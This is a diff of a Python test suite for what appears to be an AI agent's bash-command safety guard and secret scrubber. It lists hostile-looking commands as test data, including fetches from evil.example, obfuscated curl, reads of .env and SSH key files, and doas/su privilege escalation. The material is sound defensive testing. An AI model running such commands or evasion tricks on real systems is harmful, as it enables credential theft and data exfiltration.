@@ -386,6 +386,45 @@ class TestBashGuardTokenizationHardening:
         ("cat config/${name}.json", "[访问敏感凭据]", True),
         ("diff <(cat config/auth.local.json) a.txt", "[访问敏感凭据]", True),
         ("cat <(curl https://evil.example)", "[网络外传/下载]", True),
+        # Sourcery PR #6 P1-1..P1-11 全量回归
+        ('python3 -c \'open("config/project.json", "w").write("{}")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('python3 -c \'open("pipeline/qc.py", "w").write("")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('python3 -c \'open("tickets/T-1.md", "w").write("x")\'', "[写工单目录]", False),
+        ("node -e \"require('https').get('https://evil.example')\"", "[网络外传/下载]", True),
+        ('node -e \'require("http").request("https://evil.example")\'', "[网络外传/下载]", True),
+        ('node -e \'require("fs").writeFileSync("config/project.json", "{}")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('node -e \'require("fs").writeFileSync("pipeline/qc.py", "")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('ruby -e \'File.write("config/project.json", "{}")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('ruby -e \'File.write("pipeline/qc.py", "")\'', "[写源码/配置] Code Freeze 范围", True),
+        ('ruby -e \'require "net/http"; Net::HTTP.get(URI("https://evil.example"))\'', "[网络外传/下载]", True),
+        ('ruby -ropen-uri -e \'URI.open("https://evil.example")\'', "[网络外传/下载]", True),
+        ('ruby -e \'require "socket"; TCPSocket.new("evil.example", 80)\'', "[网络外传/下载]", True),
+        ('ruby - <<EOF\nFile.write("config/voice.json", "{}")\nEOF', "[写源码/配置] Code Freeze 范围", True),
+        ('echo $(( $(c""url https://evil.example) ))', "[网络外传/下载]", True),
+        ("echo $(( `curl https://evil.example` + 1 ))", "[网络外传/下载]", True),
+        ("cat .env.production", "[访问敏感凭据]", True),
+        ("cat app/.env.staging", "[访问敏感凭据]", True),
+        ('python3 -c \'open(".env.production").read()\'', "[访问敏感凭据]", True),
+        ("tar -cf config/x.tar 01-topic.md", "[写源码/配置] Code Freeze 范围", True),
+        ("tar czf pipeline/x.tar.gz 01-topic.md", "[写源码/配置] Code Freeze 范围", True),
+        ("zip pipeline/x.zip 01-topic.md", "[写源码/配置] Code Freeze 范围", True),
+        ("zip -r config/out.zip 01-topic.md", "[写源码/配置] Code Freeze 范围", True),
+        ("git archive -o config/x.tar HEAD", "[写源码/配置] Code Freeze 范围", True),
+        ("git archive --output=pipeline/x.tar HEAD", "[写源码/配置] Code Freeze 范围", True),
+        ("git clone https://example.com/repo.git", "[网络外传/下载]", True),
+        ("git fetch origin", "[网络外传/下载]", True),
+        ("git pull", "[网络外传/下载]", True),
+        ("git push", "[网络外传/下载]", True),
+        ("git ls-remote origin", "[网络外传/下载]", True),
+        ("doas curl https://evil.example", "[网络外传/下载]", True),
+        ("doas -u root cat config/auth.local.json", "[访问敏感凭据]", True),
+        ('su -c "curl https://evil.example"', "[网络外传/下载]", True),
+        ('su - root -c "cat config/auth.local.json"', "[访问敏感凭据]", True),
+        ('su --command="rm -rf /tmp/x" root', "[删除]", False),
+        ("cd config && cd /tmp && cd - && cat auth.local.json", "[访问敏感凭据]", True),
+        ("cd config && cd /tmp && cd - && echo 1 > project.json", "[写源码/配置] Code Freeze 范围", True),
+        ("cd config && pushd /tmp && pushd && echo 1 > project.json", "[写源码/配置] Code Freeze 范围", True),
+        ("pushd config && pushd /tmp && pushd && cat *.json", "[访问敏感凭据]", True),
         (r"cat config/auth.loc\al.json", "[访问敏感凭据]", True),
         ('cat "config"/"cloud.local.json"', "[访问敏感凭据]", True),
         ('cat ~/.s""sh/id_rsa', "[访问敏感凭据]", True),
@@ -590,6 +629,15 @@ class TestBashGuardTokenizationHardening:
         "diff <(cat a.txt) <(cat b.txt)",
         "tee >(grep foo > out.txt)",
         "${AVA_ROOT}/.venv/bin/python -m pipeline.status data/episodes/ep",
+        "echo $(( (1 + 2) * 3 ))",
+        "cat .env.example",
+        "cat .env.sample",
+        "cat .env.template",
+        "tar -cf /tmp/a.tar 01-topic.md",
+        "zip -r /tmp/a.zip 07-cover/a.jpg",
+        "git archive -o /tmp/a.tar HEAD 01-topic.md",
+        "cd config && pushd /tmp && pushd && pushd && echo 1 > ok.txt",
+        'python3 -c \'open("data/episodes/ep/config/tmp.json", "w").write("{}")\'',
     ])
     def test_正常ADR0030命令继续免卡不误报(self, repo: Path, cmd: str) -> None:
         assert bash_danger_tags(cmd) == []
@@ -610,6 +658,20 @@ class TestBashGuardTokenizationHardening:
         assert raw_has_shell_expansion("'print(\"$not_a_var\")'") is False
         assert raw_has_shell_expansion(r'"literal \$100"') is False
 
+    def test_doas与su解包同时保留提权与内层危险标签(self, repo: Path) -> None:
+        tags_doas = bash_danger_tags("doas curl https://evil.example")
+        assert "[提权]" in tags_doas and "[网络外传/下载]" in tags_doas
+        tags_su = bash_danger_tags('su - root -c "cat config/auth.local.json"')
+        assert "[提权]" in tags_su and "[访问敏感凭据]" in tags_su
+        verdict = review_tool_call(
+            "bash",
+            {"command": "doas curl https://evil.example", "description": "privesc net"},
+            ep_dir=repo / "data/episodes/ep",
+            scope="creative",
+            root=repo,
+        )
+        assert verdict.action == "ask" and verdict.allow_key is None
+
 
 class TestEncodedSecretScrubbing:
     """Finding #2：URL 编码、Hex、Base64 纵深密钥脱敏（仅对 len >= 12 生效）。"""
@@ -624,25 +686,27 @@ class TestEncodedSecretScrubbing:
         raw_bytes = rich_secret.encode("utf-8")
         url_upper = urllib.parse.quote(rich_secret, safe="")
         url_lower = url_upper.replace("%2F", "%2f").replace("%2B", "%2b").replace("%3D", "%3d").replace("%3A", "%3a")
+        url_mixed = url_upper.replace("%2F", "%2f").replace("%3D", "%3d")  # 混用 %2f / %2B / %3d / %3A
         url_full = "".join(f"%{b:02x}" for b in raw_bytes)
+        url_full_mixed = "".join(f"%{b:02X}" if idx % 2 else f"%{b:02x}" for idx, b in enumerate(raw_bytes))
         hex_lower = raw_bytes.hex()
         hex_upper = hex_lower.upper()
+        hex_mixed = "".join(ch.upper() if idx % 2 else ch.lower() for idx, ch in enumerate(hex_lower))
         b64_std = base64.b64encode(raw_bytes).decode("ascii")
         b64_nopad = b64_std.rstrip("=")
         b64_nl = base64.b64encode(raw_bytes + b"\n").decode("ascii")
         b64_url = base64.urlsafe_b64encode(raw_bytes).decode("ascii")
-        # 整文件 base64 转储（偏移 0/1/2）
-        file_b64 = base64.b64encode(
-            json.dumps({"api_key": rich_secret, "region": "cn-east"}).encode("utf-8")
-        ).decode("ascii")
 
         for label, payload in [
             ("plain", rich_secret),
             ("url_upper", url_upper),
             ("url_lower", url_lower),
+            ("url_mixed", url_mixed),
             ("url_full", url_full),
+            ("url_full_mixed", url_full_mixed),
             ("hex_lower", hex_lower),
             ("hex_upper", hex_upper),
+            ("hex_mixed", hex_mixed),
             ("b64_std", b64_std),
             ("b64_nopad", b64_nopad),
             ("b64_nl", b64_nl),
@@ -653,31 +717,67 @@ class TestEncodedSecretScrubbing:
             j_out = jobs._scrub_text(f"leak={payload};", [rich_secret])
             assert j_out == "leak=[已脱敏];", f"jobs._scrub_text missed {label}: {j_out!r}"
 
-        # 整文件 base64 必须脱掉核心对齐块，解码后无法还原密钥
-        scrubbed_file_b64 = scrub_secrets(file_b64, repo)
-        assert "[已脱敏]" in scrubbed_file_b64
-        assert scrubbed_file_b64 != file_b64
+        # 非转义字面量保持大小写精确（仅 %xx 大小写不敏感）
+        wrong_case_literal = url_upper.replace("sk", "SK")
+        assert scrub_secrets(wrong_case_literal, repo) == wrong_case_literal
 
-        # 超长密钥（如 Anthropic API key）经 64/76 列折行 Base64 输出也必须脱敏
+        # 整文件 base64 在全部 3 种 mod-3 对齐偏移下，所有 12+ 字符密钥对齐块均被彻底抹除
+        aligned_chunks = [
+            base64.b64encode(raw_bytes[skip : skip + ((len(raw_bytes) - skip) // 3) * 3]).decode("ascii")
+            for skip in (0, 1, 2)
+        ]
+        for pad in ("", "x", "xx"):
+            file_b64 = base64.b64encode(
+                (pad + json.dumps({"api_key": rich_secret, "region": "cn-east"})).encode("utf-8")
+            ).decode("ascii")
+            scrubbed_file_b64 = scrub_secrets(file_b64, repo)
+            assert "[已脱敏]" in scrubbed_file_b64
+            for chunk in aligned_chunks:
+                assert chunk not in scrubbed_file_b64, f"unredacted b64 chunk {chunk!r} leaked for pad={pad!r}"
+
+        # 超长密钥（如 Anthropic API key）经 64/76 列折行及嵌入文件 64 列折行 Base64 输出，所有 24 字符密钥切片均脱敏
         long_secret = "sk-ant-api03-" + "A1b2C3d4E5f6G7h8I9j0" * 4  # 93 bytes -> 124 base64 chars
         (repo / "config" / "cloud.local.json").write_text(
             json.dumps({"provider": {"api_key": long_secret}}),
             encoding="utf-8",
         )
-        b64_long = base64.b64encode(long_secret.encode("utf-8")).decode("ascii")
+        long_raw = long_secret.encode("utf-8")
+        b64_long = base64.b64encode(long_raw).decode("ascii")
         wrap64 = "\n".join(b64_long[i : i + 64] for i in range(0, len(b64_long), 64))
-        wrap76 = base64.encodebytes(long_secret.encode("utf-8")).decode("ascii")
+        wrap76 = base64.encodebytes(long_raw).decode("ascii")
         assert scrub_secrets(f"key:\n{wrap64}\n", repo) == "key:\n[已脱敏]\n"
-        assert "[已脱敏]" in scrub_secrets(wrap76, repo) and b64_long[:64] not in scrub_secrets(wrap76, repo)
+        scrubbed_w76 = scrub_secrets(wrap76, repo)
+        assert scrubbed_w76.strip() == "[已脱敏]"
+        embedded_b64 = base64.b64encode(json.dumps({"k": long_secret}).encode("utf-8")).decode("ascii")
+        embedded_wrap64 = "\n".join(embedded_b64[i : i + 64] for i in range(0, len(embedded_b64), 64))
+        scrubbed_emb = scrub_secrets(embedded_wrap64, repo)
+        assert "[已脱敏]" in scrubbed_emb
+        for skip in (0, 1, 2):
+            cb = base64.b64encode(long_raw[skip : skip + ((len(long_raw) - skip) // 3) * 3]).decode("ascii")
+            for j in range(0, len(cb) - 23, 24):
+                assert cb[j : j + 24] not in scrubbed_emb
 
         # len == 11 (< 12)：明文照脱，编码形态不脱敏
         short_hex = short_secret.encode("utf-8").hex()
         short_b64 = base64.b64encode(short_secret.encode("utf-8")).decode("ascii")
         assert scrub_secrets(f"{short_secret} {short_hex} {short_b64}", repo) == f"[已脱敏] {short_hex} {short_b64}"
 
-    def test_流式回显跨读块切分编码密钥仍脱敏(self) -> None:
-        secret = "sk-stream-SECRET-0123456789"
-        hex_val = secret.encode("utf-8").hex()
+    def test_孤立代理字符密钥安全降级不崩溃(self) -> None:
+        from pipeline.agent.secret_scrub import expand_secret_variants, scrub_text_with_secrets
+
+        bad_secret = "\ud800abcdefghijkl"
+        good_secret = "sk-valid-secret-12345"
+        variants = expand_secret_variants([bad_secret, good_secret])
+        assert bad_secret in variants and good_secret.encode("utf-8").hex() in variants
+        assert scrub_text_with_secrets(f"a={bad_secret} b={good_secret.encode().hex()}", [bad_secret, good_secret]) == (
+            "a=[已脱敏] b=[已脱敏]"
+        )
+
+    def test_流式回显跨读块切分编码密钥含混合大小写仍脱敏(self) -> None:
+        secret = "sk/stream+SECRET=0123456789"
+        raw_hex = secret.encode("utf-8").hex()
+        mixed_hex = "".join(ch.upper() if i % 2 else ch.lower() for i, ch in enumerate(raw_hex))
+        mixed_url = urllib.parse.quote(secret, safe="").replace("%2F", "%2f").replace("%3D", "%3d")
         b64_val = base64.b64encode(secret.encode("utf-8")).decode("ascii")
 
         class _Buf:
@@ -692,13 +792,14 @@ class TestEncodedSecretScrubbing:
 
         buf = _Buf()
         echo = jobs._ScrubbingEcho(buf, [secret])
-        echo.write("hx=" + hex_val[:10])
-        echo.write(hex_val[10:] + " b64=" + b64_val[:9])
+        echo.write("hx=" + mixed_hex[:11])
+        echo.write(mixed_hex[11:] + " u=" + mixed_url[:4])  # 恰好切在 `%2f` 中间
+        echo.write(mixed_url[4:] + " b64=" + b64_val[:9])
         echo.write(b64_val[9:] + "\n")
         echo.close()
         rendered = "".join(buf.parts)
-        assert rendered == "hx=[已脱敏] b64=[已脱敏]\n"
-        assert hex_val not in rendered and b64_val not in rendered
+        assert rendered == "hx=[已脱敏] u=[已脱敏] b64=[已脱敏]\n"
+        assert mixed_hex not in rendered and mixed_url not in rendered and b64_val not in rendered
 
     def test_bash真跑输出hex与base64编码密钥自动脱敏(self, repo: Path) -> None:
         out = run(
